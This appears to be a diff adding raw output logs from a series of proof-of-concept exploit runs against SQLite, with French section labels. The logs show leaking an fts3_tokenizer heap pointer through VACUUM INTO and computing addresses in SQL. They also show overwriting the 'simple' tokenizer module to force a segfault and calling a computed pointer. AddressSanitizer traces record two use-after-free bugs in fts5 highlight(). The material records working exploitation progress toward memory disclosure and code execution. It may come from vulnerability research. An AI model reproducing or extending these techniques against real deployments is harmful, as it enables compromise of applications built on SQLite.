@@ -1,0 +1,50 @@
+== 1. leak fts3_tokenizer via VACUUM
+VACUUM main INTO '/tmp/sqlite-leak/sqlite-leak-pocs/leak1_out.db': rc=0 extended=0 err=(none)
+schema: [('table', 'victim', 2), ('table', 'pwn', 3), ('view', 'pwn', 0)]
+pwn row (leak hex + vue=1): [('605286F12C5F0000',), (1,)]
+== 2. deux lignes sqlite_schema dans le meme VACUUM (etat Fts3Hash conserve)
+VACUUM main INTO '/tmp/sqlite-leak/sqlite-leak-pocs/leak2_out.db': rc=0 extended=0 err=(none)
+p1 [(b'`\x92F\xde\xd8c\x00\x00',), (1,)]
+p2 [('609246DED8630000',), (1,)]
+== 3. arithmetique de pointeur en SQL
+C050D31863620000|0000626318D35100|0051D31863620000
+0051D31863620000|0051D31863620000
+== 4. ecrasement du module 'simple' + declenchement ft4 (crash attendu sur x86_64)
+Segmentation fault
+rc=139
+   controle sans la ligne rowid 21 (pwn2) :
+VACUUM main INTO '/tmp/sqlite-leak/sqlite-leak-pocs/leak4b_out.db': rc=0 extended=0 err=(none)
+rc=0
+== 5. controle avec pointeur valide ('copy' = simple)
+VACUUM main INTO '/tmp/sqlite-leak/sqlite-leak-pocs/leak5_out.db': rc=0 extended=0 err=(none)
+pwn2: [(1,), (1,)]
+== 6. pointeur calcule (leak + 0x40) en SQL puis appele (rowid 20 -> 21)
+VACUUM main INTO '/tmp/sqlite-leak/sqlite-leak-pocs/leak6_out.db': rc=0 extended=0 err=(none)
+pwn1 (blob 8 o): [(b'\xa0R\x98\x03\xf9W\x00\x00',)]
+pwn2 (declencheur): [(1,), (1,)]
+== 7. CVE-2026-154741 via VACUUM
+VACUUM main INTO '/tmp/sqlite-leak/sqlite-leak-pocs/leak741_out.db': rc=0 extended=0 err=(none)
+pwn (hex 48 o du corps): [('303030303030303030303030303030303030303030303030303030303030303030303030303030303030303030303030',)]
+==23869==ERROR: AddressSanitizer: heap-use-after-free on address 0x521000006508 at pc 0x7582e2dde96f bp 0x7ffec3314f50 sp 0x7ffec33146f8
+READ of size 4101 at 0x521000006508 thread T0
+    #1 0x59dbd8496d7f in fts5HighlightAppend /tmp/sqlite-leak/sqlite-amalgamation-3540000/sqlite3.c:246086
+    #17 0x59dbd85a12a6 in execSql /tmp/sqlite-leak/sqlite-amalgamation-3540000/sqlite3.c:162146
+    #18 0x59dbd85a131a in execSql /tmp/sqlite-leak/sqlite-amalgamation-3540000/sqlite3.c:162157
+    #19 0x59dbd85a1539 in execSqlF /tmp/sqlite-leak/sqlite-amalgamation-3540000/sqlite3.c:162177
+== 8. CVE-2026-152923 via VACUUM (une seule requete, p=1)
+VACUUM main INTO '/tmp/sqlite-leak/sqlite-leak-pocs/p923_leak.out': rc=0 extended=0 err=(none)
+pwn.v: parts lens: [1, 1, 23552]
+highlight(): len 11776 head b'alpha [beta] alpha [beta] alpha [beta] alpha [beta] alpha [b' tail b'a beta alpha beta alpha beta alpha beta '
+==23876==ERROR: AddressSanitizer: heap-use-after-free on address 0x51d00000c88a at pc 0x59fae584f41e bp 0x7ffcecaa6290 sp 0x7ffcecaa6280
+READ of size 1 at 0x51d00000c88a thread T0
+    #0 0x59fae584f41d in sqlite3Fts5PoslistNext64 /tmp/sqlite-leak/sqlite-amalgamation-3540000/sqlite3.c:246956
+    #6 0x59fae59562f8 in fts5HighlightFunction /tmp/sqlite-leak/sqlite-amalgamation-3540000/sqlite3.c:246215
+    #15 0x59fae59eb0c7 in sqlite3RunVacuum /tmp/sqlite-leak/sqlite-amalgamation-3540000/sqlite3.c:162405
+    #18 0x59fae59eb0c7 in sqlite3RunVacuum /tmp/sqlite-leak/sqlite-amalgamation-3540000/sqlite3.c:162405
+== 9. balayage p=0..5 (p923_loop.py)
+p=0 sim_rc=3 last=VACUUM main INTO '/tmp/sqlite-leak/p923-hdar5jzg/p923_0.out': rc=1 extended=1 err=no such cursor: 0 val=readerr no such table: pwn
+p=1 sim_rc=0 last=VACUUM main INTO '/tmp/sqlite-leak/p923-hdar5jzg/p923_1.out': rc=0 extended=0 err=(none) val=[('1,1,11774',), (1,)]
+p=2 sim_rc=0 last=VACUUM main INTO '/tmp/sqlite-leak/p923-hdar5jzg/p923_2.out': rc=0 extended=0 err=(none) val=[('1,1,1,11832',), (1,)]
+p=3 sim_rc=0 last=VACUUM main INTO '/tmp/sqlite-leak/p923-hdar5jzg/p923_3.out': rc=0 extended=0 err=(none) val=[('1,1,1,1,11832',), (1,)]
+p=4 sim_rc=0 last=VACUUM main INTO '/tmp/sqlite-leak/p923-hdar5jzg/p923_4.out': rc=0 extended=0 err=(none) val=[('1,1,1,1,1,13314',), (1,)]
+p=5 sim_rc=0 last=VACUUM main INTO '/tmp/sqlite-leak/p923-hdar5jzg/p923_5.out': rc=0 extended=0 err=(none) val=[('1,1,1,1,1,1,11278',), (1,)]
